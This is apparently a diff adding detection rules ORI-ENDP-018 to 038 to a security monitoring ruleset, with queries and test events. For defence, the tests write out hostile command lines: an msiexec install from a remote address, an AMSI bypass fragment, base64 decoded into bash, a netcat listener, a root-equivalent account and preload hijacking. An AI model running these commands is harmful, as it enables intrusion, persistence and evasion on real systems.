@@ -292,3 +292,356 @@ rules:
         - [{source_type: linux, command_line: "docker run --privileged -it alpine sh"}]
       quiet:
         - [{source_type: linux, command_line: docker run -d nginx}]
+  - id: ORI-ENDP-018
+    name: Build tool of .NET started by a script or document
+    severity: high
+    confidence: 70
+    mitre: [T1127.001, T1218.004, T1218.009]
+    sources: [windows]
+    description: A tool that can run code from a text file was started by an Office program or a script.
+    false_positives: Developers.
+    investigation: Read the file in the command line.
+    response: Isolate the computer.
+    logic:
+      query: >-
+        action:process_start process:installutil.exe,regasm.exe,regsvcs.exe,msbuild.exe
+        parent_process:winword.exe,excel.exe,powerpnt.exe,outlook.exe,wscript.exe,cscript.exe,mshta.exe,powershell.exe
+      group_by: [host, user]
+    tests:
+      fires:
+        - [{source_type: windows, process: msbuild.exe, parent_process: winword.exe}]
+      quiet:
+        - [{source_type: windows, process: msbuild.exe, parent_process: devenv.exe}]
+  - id: ORI-ENDP-019
+    name: Help file started a program
+    severity: high
+    confidence: 80
+    mitre: [T1218.001]
+    sources: [windows]
+    description: The viewer for help files started a command interpreter.
+    false_positives: None are known.
+    investigation: Find the help file and where it came from.
+    response: Isolate the computer, and delete the file everywhere.
+    logic: {query: 'action:process_start parent_process:hh.exe process:cmd.exe,powershell.exe,wscript.exe,cscript.exe,mshta.exe,rundll32.exe', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: windows, process: powershell.exe, parent_process: hh.exe}]
+      quiet:
+        - [{source_type: windows, process: hh.exe, parent_process: explorer.exe}]
+  - id: ORI-ENDP-020
+    name: Installation package loaded from the internet
+    severity: high
+    confidence: 70
+    mitre: [T1218.007]
+    sources: [windows]
+    description: The Windows installer got a package from a web address.
+    false_positives: Software distribution.
+    investigation: Check the address and the package.
+    response: Isolate the computer if the address is unknown.
+    logic: {query: 'action:process_start process:msiexec.exe command_line:*http://*,*https://*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: windows, command_line: 'msiexec /q /i http://203.0.113.5/a.msi', process: msiexec.exe}]
+      quiet:
+        - [{source_type: windows, command_line: 'msiexec /i C:\setup\a.msi', process: msiexec.exe}]
+  - id: ORI-ENDP-021
+    name: Connection manager profile installed silently
+    severity: high
+    confidence: 80
+    mitre: [T1218.003]
+    sources: [windows]
+    description: >-
+      The program cmstp installed a profile without a question. It can run code past application
+      control.
+    false_positives: Old VPN software.
+    investigation: Read the INF file.
+    response: Isolate the computer.
+    logic: {query: 'action:process_start process:cmstp.exe command_line:*/s*,*/ni*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: windows, command_line: 'cmstp.exe /ni /s c:\temp\a.inf', process: cmstp.exe}]
+      quiet:
+        - [{source_type: windows, command_line: 'cmstp.exe c:\vpn\corp.inf', process: cmstp.exe}]
+  - id: ORI-ENDP-022
+    name: Script started from a download or temporary folder
+    severity: high
+    confidence: 65
+    mitre: [T1059.005, T1059.007, T1204.002]
+    sources: [windows]
+    description: The Windows script host ran a file from a folder where downloads land.
+    false_positives: A few installers.
+    investigation: Open the script in a text editor.
+    response: Isolate the computer, and look for the sender of the file.
+    logic: {query: 'action:process_start process:wscript.exe,cscript.exe command_line:*\downloads\*,*\appdata\local\temp\*,*\users\public\*,*.zip\*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: windows, command_line: 'wscript.exe "C:\Users\alice\Downloads\invoice.js"', process: wscript.exe}]
+      quiet:
+        - [{source_type: windows, command_line: 'cscript.exe C:\Windows\System32\slmgr.vbs /dli', process: cscript.exe}]
+  - id: ORI-ENDP-023
+    name: Protection of PowerShell passed by
+    severity: critical
+    confidence: 90
+    mitre: [T1562.001, T1059.001]
+    sources: [windows]
+    description: A command that turns off the check of scripts for malware (AMSI).
+    false_positives: A security test.
+    investigation: Read the whole script block, and what came after it.
+    response: Isolate the computer.
+    logic: {query: 'action:process_start command_line:*amsiutils*,*amsiinitfailed*,*amsiscanbuffer*,*amsi.dll*writeprocessmemory*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: windows, command_line: '[Ref].Assembly.GetType(''System.Management.Automation.AmsiUtils'')', process: powershell.exe}]
+      quiet:
+        - [{source_type: windows, command_line: Get-MpPreference, process: powershell.exe}]
+  - id: ORI-ENDP-024
+    name: Old version of PowerShell started
+    severity: high
+    confidence: 75
+    mitre: [T1562.010, T1059.001]
+    sources: [windows]
+    description: PowerShell was started in version 2, which writes no log of its scripts.
+    false_positives: Very old scripts.
+    investigation: See what ran in the session.
+    response: Remove version 2 from Windows.
+    logic: {query: 'action:process_start process:powershell.exe command_line:"*-version 2*","*-v 2*","*-ver 2*"', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: windows, command_line: 'powershell -version 2 -c whoami', process: powershell.exe}]
+      quiet:
+        - [{source_type: windows, command_line: 'powershell -c $PSVersionTable', process: powershell.exe}]
+  - id: ORI-ENDP-025
+    name: Program compiled by a script
+    severity: medium
+    confidence: 60
+    mitre: [T1027.004]
+    sources: [windows]
+    description: A script compiled a program on the computer.
+    false_positives: Some management tools compile helpers.
+    investigation: Look for the new file in the temporary folder.
+    response: Isolate the computer if the script is unknown.
+    logic: {query: 'action:process_start process:csc.exe,vbc.exe parent_process:powershell.exe,wscript.exe,cscript.exe,mshta.exe,winword.exe,excel.exe', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: windows, process: csc.exe, parent_process: powershell.exe}]
+      quiet:
+        - [{source_type: windows, process: csc.exe, parent_process: msbuild.exe}]
+  - id: ORI-ENDP-026
+    name: Program started from an unusual folder
+    severity: high
+    confidence: 75
+    mitre: [T1036.005, T1564]
+    sources: [windows]
+    description: A program ran from the recycle bin or a folder of Windows that holds no programs.
+    false_positives: None are known.
+    investigation: Check the file and when it was written.
+    response: Isolate the computer.
+    logic:
+      query: >-
+        action:process_start
+        process_path:*\$recycle.bin\*,*\perflogs\*,*\windows\fonts\*,*\windows\debug\*,*\windows\help\*,*\windows\media\*,*\programdata\microsoft\windows\caches\*
+      group_by: [host, user]
+    tests:
+      fires:
+        - [{source_type: windows, process: a.exe, process_path: 'C:\PerfLogs\a.exe'}]
+      quiet:
+        - [{source_type: windows, process: a.exe, process_path: 'C:\Windows\System32\a.exe'}]
+  - id: ORI-ENDP-027
+    name: Program with two endings
+    severity: high
+    confidence: 85
+    mitre: [T1036.007]
+    sources: [windows]
+    description: A program that pretends to be a document, such as invoice.pdf.exe.
+    false_positives: None are known.
+    investigation: Find where the file came from.
+    response: Isolate the computer, and delete the file everywhere.
+    logic: {query: 'action:process_start process_path:*.pdf.exe,*.doc.exe,*.docx.exe,*.xls.exe,*.xlsx.exe,*.jpg.exe,*.png.exe,*.txt.exe,*.pdf.scr,*.docx.scr', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: windows, process: invoice.pdf.exe, process_path: 'C:\Users\alice\invoice.pdf.exe'}]
+      quiet:
+        - [{source_type: windows, process: invoice.exe, process_path: 'C:\Users\alice\invoice.exe'}]
+  - id: ORI-ENDP-028
+    name: Digital currency miner started
+    severity: high
+    confidence: 85
+    mitre: [T1496]
+    sources: [windows, linux]
+    description: A program with the options of a miner.
+    false_positives: None in a company.
+    investigation: 'Find how it came there: often a weak password or an old web application.'
+    response: Stop the program, and close the way in.
+    logic: {query: 'action:process_start,privilege_use command_line:*stratum+tcp*,*stratum+ssl*,*xmrig*,*minerd*,*--donate-level*,*cryptonight*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: windows, command_line: './kthread -o stratum+tcp://pool.example:3333', process: kthread}]
+      quiet:
+        - [{source_type: windows, command_line: './kthread --help', process: kthread}]
+  - id: ORI-ENDP-029
+    name: Program runs from a temporary folder on Linux
+    severity: medium
+    confidence: 55
+    mitre: [T1059.004, T1036.005]
+    sources: [linux]
+    description: A program was started from a folder where everybody can write.
+    false_positives: Installers and builds.
+    investigation: Check the file and its owner.
+    response: Stop the program, and keep a copy of the file.
+    logic: {query: 'source_type:linux,falco,osquery,wazuh action:process_start process_path:/tmp/*,/var/tmp/*,/dev/shm/*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: linux, process: x, process_path: '/dev/shm/x'}]
+      quiet:
+        - [{source_type: linux, process: x, process_path: '/usr/bin/x'}]
+  - id: ORI-ENDP-030
+    name: Program may run with the rights of its owner
+    severity: high
+    confidence: 75
+    mitre: [T1548.001]
+    sources: [linux]
+    description: The special right setuid was given to a file.
+    false_positives: The installation of a few system tools.
+    investigation: See which file it is, and who owns it.
+    response: Remove the right, and look for other such files.
+    logic: {query: 'source_type:linux action:process_start,privilege_use command_line:"*chmod u+s*","*chmod +s*","*chmod 4755*","*chmod 4777*","*chmod 6755*"', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: linux, command_line: 'chmod u+s /tmp/bash', process: chmod}]
+      quiet:
+        - [{source_type: linux, command_line: 'chmod 755 /tmp/bash', process: chmod}]
+  - id: ORI-ENDP-031
+    name: Kernel module loaded by hand
+    severity: medium
+    confidence: 60
+    mitre: [T1547.006]
+    sources: [linux]
+    description: A module was loaded into the kernel from the command line.
+    false_positives: The setup of drivers.
+    investigation: Check the file of the module.
+    response: Restart from a clean image if the module is unknown.
+    logic: {query: 'source_type:linux action:process_start,privilege_use command_line:"*insmod *","*modprobe *"', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: linux, command_line: 'insmod /root/rk.ko', process: insmod}]
+      quiet:
+        - [{source_type: linux, command_line: lsmod, process: lsmod}]
+  - id: ORI-ENDP-032
+    name: Library that is loaded into every program changed
+    severity: critical
+    confidence: 85
+    mitre: [T1574.006]
+    sources: [linux]
+    description: The file ld.so.preload was changed. Every program then loads the library that it names.
+    false_positives: A few performance tools.
+    investigation: See which library is named, and check it.
+    response: Remove the entry from a rescue system.
+    logic: {query: 'source_type:linux,falco,osquery,wazuh action:process_start,privilege_use,file_changed command_line:*ld.so.preload*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: linux, command_line: 'echo /lib/x.so > /etc/ld.so.preload', process: sh}]
+      quiet:
+        - [{source_type: linux, command_line: ldconfig, process: ldconfig}]
+  - id: ORI-ENDP-033
+    name: Hidden text decoded and run on Linux
+    severity: high
+    confidence: 80
+    mitre: [T1140, T1027]
+    sources: [linux]
+    description: Encoded text was decoded and given to a shell.
+    false_positives: A few installers.
+    investigation: Decode the text yourself.
+    response: Isolate the server.
+    logic: {query: 'source_type:linux action:process_start,privilege_use command_line:*base64*-d*|*sh*,*base64*--decode*|*sh*,*base64*-d*|*python*,*xxd*-r*|*sh*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: linux, command_line: 'echo aWQ= | base64 -d | bash', process: bash}]
+      quiet:
+        - [{source_type: linux, command_line: 'base64 -d key.txt', process: base64}]
+  - id: ORI-ENDP-034
+    name: Open port made with a network tool
+    severity: medium
+    confidence: 65
+    mitre: [T1095, T1059.004]
+    sources: [linux]
+    description: A tool waits for connections, or connects a program with the network.
+    false_positives: Administrators who test a firewall.
+    investigation: See who connected.
+    response: Stop the program.
+    logic: {query: 'source_type:linux action:process_start,privilege_use command_line:"*nc -l*","*ncat -l*","*nc.traditional -l*","*socat *exec*","*nc * -e *"', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: linux, command_line: 'nc -lvnp 4444', process: nc}]
+      quiet:
+        - [{source_type: linux, command_line: 'nc -z db01 5432', process: nc}]
+  - id: ORI-ENDP-035
+    name: Second account with the rights of root
+    severity: critical
+    confidence: 90
+    mitre: [T1136.001]
+    sources: [linux]
+    description: An account with the number 0 was created. It has all rights, under another name.
+    false_positives: None are known.
+    investigation: See who created it.
+    response: Delete the account, and check the server for more.
+    logic: {query: 'source_type:linux action:process_start,privilege_use command_line:*useradd*-o*-u*0*,*usermod*-o*-u*0*,*adduser*--uid*0*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: linux, command_line: 'useradd -o -u 0 -g 0 backup2', process: useradd}]
+      quiet:
+        - [{source_type: linux, command_line: 'useradd -m bob', process: useradd}]
+  - id: ORI-ENDP-036
+    name: Shell opened with a programming language
+    severity: high
+    confidence: 75
+    mitre: [T1059.006]
+    sources: [linux, windows]
+    description: >-
+      A one-line program that opens a full terminal. Attackers do this after they broke in through the
+      web.
+    false_positives: Administrators inside containers.
+    investigation: 'See the parent process: a web server means a break-in.'
+    response: Isolate the server.
+    logic: {query: 'action:process_start,privilege_use command_line:*pty.spawn*,*python*-c*import*socket*,*perl*-e*socket*,*ruby*-rsocket*,*php*-r*fsockopen*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: windows, command_line: 'python3 -c ''import pty; pty.spawn("/bin/bash")''', process: python3}]
+      quiet:
+        - [{source_type: windows, command_line: 'python3 app.py', process: python3}]
+  - id: ORI-ENDP-037
+    name: Tool that looks for weaknesses started
+    severity: high
+    confidence: 80
+    mitre: [T1083, T1082]
+    sources: [linux, windows]
+    description: A known script that searches a Linux server for ways to more rights.
+    false_positives: A security test.
+    investigation: See which user ran it, and what it found.
+    response: Isolate the server, and close what the tool found.
+    logic: {query: 'action:process_start,privilege_use command_line:*linpeas*,*linenum*,*linux-exploit-suggester*,*pspy64*,*winpeas*,*powerup.ps1*,*seatbelt*,"*find / -perm*"', group_by: [host, user]}
+    tests:
+      fires:
+        - [{source_type: windows, command_line: 'bash /tmp/linpeas.sh', process: bash}]
+      quiet:
+        - [{source_type: windows, command_line: 'find /home -name x', process: find}]
+  - id: ORI-ENDP-038
+    name: Vulnerable driver loaded
+    severity: critical
+    confidence: 85
+    mitre: [T1068, T1562.001]
+    sources: [windows]
+    description: >-
+      A driver with a known weakness was loaded. Attackers bring it along to stop security software.
+    false_positives: Old tools of hardware vendors.
+    investigation: See which program loaded it.
+    response: Isolate the computer. Turn on the block list for drivers.
+    logic:
+      query: >-
+        action:image_loaded
+        file_path:*\rtcore64.sys,*\dbutil_2_3.sys,*\gdrv.sys,*\procexp152.sys,*\winring0x64.sys,*\aswarpot.sys,*\iqvw64e.sys,*\zamguard64.sys,*\truesight.sys
+      group_by: [host]
+    tests:
+      fires:
+        - [{source_type: windows, action: image_loaded, file_path: 'C:\Windows\Temp\RTCore64.sys'}]
+      quiet:
+        - [{source_type: windows, action: image_loaded, file_path: 'C:\Windows\System32\drivers\tcpip.sys'}]
